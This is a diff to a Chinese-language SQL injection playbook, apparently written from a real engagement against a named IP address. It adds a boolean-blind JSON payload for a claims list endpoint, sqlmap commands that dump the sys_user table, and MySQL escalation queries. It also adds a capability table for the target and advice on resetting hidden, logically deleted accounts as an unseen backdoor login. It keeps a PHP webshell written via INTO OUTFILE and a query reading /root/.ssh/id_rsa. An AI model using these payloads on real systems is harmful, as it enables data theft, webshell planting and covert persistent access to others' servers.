@@ -239,6 +239,40 @@ for p in payloads:
  print(f"[{r.status_code}] {p}")
 ```
 
+### 7.1 注入点在哪：**列表页的搜索/筛选字段**，不是详情页的业务参数
+
+实战教训（254 轮没找到，最后在列表页命中）：先测了 `statistics/detail` 的日期参数，全是干净的；
+真正的注入点是 `POST /api/claim/claim/page` 的 `entity.claimNo` —— **列表页搜索框字段**。
+
+原因很直白：列表查询是动态拼 WHERE 的地方（`${}` 拼接），详情查询多走主键参数化。
+**优先队列**：
+
+1. 列表/分页接口的搜索框：`entity.*` / `query.*` / `search*` / `keyword` / `name` / `no` / `code`
+2. 排序字段：`sort` / `orderBy` / `order` / `column`
+3. 时间范围：`startTime` / `endTime`（**这两个通常是安全的，别一上来就耗在这儿**）
+4. 导出接口：`/export`、`/download`（同一套 WHERE，往往无 WAF）
+
+JSON 嵌套结构（Java/MyBatis 常见）：
+```json
+{"page":{"page":1,"pageSize":5},"entity":{"claimNo":"PBX' AND 2108=(SELECT (CASE WHEN (2108=2108) THEN 2108 ELSE (SELECT 2913 UNION SELECT 7182) END))-- -"}}
+```
+
+### 7.2 sqlmap 打 JSON 请求的正确姿势
+
+```bash
+# 1) 抓完整请求存文件，在注入点上加 * 标记
+#    POST /api/claim/claim/page HTTP/1.1
+#    ...
+#    {"page":{"page":1,"pageSize":5},"entity":{"claimNo":"PBX*"}}
+# 2) 布尔盲注优先（JSON 体里 UNION 常被结构破坏）
+sqlmap -r runs/sqli-claim.txt --batch --force-ssl --technique=B --dbms=mysql --current-db
+sqlmap -r runs/sqli-claim.txt --batch --force-ssl --technique=B \
+  --sql-query="SELECT COUNT(*) FROM <db>.sys_user"
+```
+
+布尔盲注速度基准：**单条 40 字符查询约 5 分钟**。要拉大表就只拉 `COUNT(*)` + 前几行样本，
+别一条条拖全库。
+
 ---
 
 ## 8. ORDER BY / LIMIT 注入
@@ -269,17 +303,62 @@ for p in payloads:
 
 ---
 
-## 10. 提权路线（MySQL）
+## 10. 提权路线（MySQL）：先问四个边界
+
+**权限够 ≠ 能写文件。** 拿到 `FILE / SUPER / EXECUTE` 之后先打这四问，别直接甩 `INTO OUTFILE`。
+
+### 10.1 四问
 
 ```sql
--- 检查当前用户权限
-SELECT user(), @@global.secure_file_priv;
+-- ① 我是谁、能不能写
+SELECT user(), current_user(), @@version, @@datadir, IFNULL(@@secure_file_priv,'NULL');
+-- ② 有没有 LOAD_FILE / OUTFILE 的库级权限
+SHOW GRANTS FOR CURRENT_USER();
+-- ③ 堆叠查询是否可用（决定能不能 CREATE FUNCTION 装 UDF）
+--    只能靠 sqlmap 报 "only available when stacked queries are supported" 判定
+-- ④ mysqld 是否被 AppArmor / SELinux 圈住（这一步最常被漏）
+```
 
--- 写 webshell（需 FILE 权限 + 知道 webroot）
+第 ④ 问的判据：**`LOAD_FILE('/etc/passwd')` 返回 `NULL` 而不是报权限错误** → 权限在、路径被 MAC 拦。
+`/etc/passwd` 世界可读，MySQL `FILE` 权限也在，还返回 NULL，只可能是 AppArmor profile（
+`/etc/apparmor.d/usr.sbin.mysqld`）或 SELinux 上下文。
+
+### 10.2 实测能力边界表（121.41.80.41，`root@'%'` + `secure_file_priv=NULL`）
+
+| 能力 | 结果 | 判据 |
+|---|---|---|
+| 读任意表 | ✅ | 布尔盲注逐字符，单条 40 字符查询约 5 分钟 |
+| `LOAD_FILE()` | ❌ | `/etc/passwd`、`/etc/hostname`、`/etc/machine-id`、`boot_id` 全 `NULL` → AppArmor 限 mysqld |
+| `INTO OUTFILE` | ⚠ 阻断 | sqlmap `--file-write` 报 `file has not been written`；写 `/tmp` 与 4 个 web 路径后全部 404 |
+| 堆叠查询 | ❌ | sqlmap 明确 `only available when stacked queries are supported` |
+| UDF（EXECUTE+FILE+SUPER 全在） | ⚠ 不可用 | 需写 `.so` 到 `plugin_dir`，写入被阻断 → 链条断在写文件 |
+
+```sql
+-- 能做的极限
+SELECT LOAD_FILE('/var/lib/mysql/<db>/<table>.frm');   -- 也许能读表结构
+SELECT ... INTO DUMPFILE '/tmp/x';                     -- 试，但按上表大概率被挡
+```
+
+结论模板：**"数据库读已完全拿下；写/命令执行被 mysqld 的 AppArmor 挡住"** ——
+不要把"有 FILE 权限"写成"可写 webshell"。
+
+### 10.3 UI 行数 ≠ DB 行数：找隐藏账号
+
+```sql
+SELECT COUNT(*) FROM sys_user;                        -- 354（DB 真值）
+-- 后台列表显示 313 行
+```
+差值 41 = 逻辑删除 / 不在列表过滤条件内的账号。**这 41 个是"后台看不见但能登录"的账号**，
+比 admin 更有价值：重置其中一个的口令 = 一条后台看不见的入口。
+
+排查：`SELECT id,username,status,deleted,create_time FROM sys_user ORDER BY id;` 对比列表接口返回的 id 集合。
+
+### 10.4 经典路径（前提全部满足才用）
+
+```sql
+-- 写 webshell（FILE + 知道 webroot + 无 AppArmor）
 SELECT "<?php system($_GET['c']);?>" INTO OUTFILE '/var/www/html/ws.php';
-
 -- 读敏感文件
-SELECT LOAD_FILE('/etc/passwd');
 SELECT LOAD_FILE('/root/.ssh/id_rsa');
 ```
 
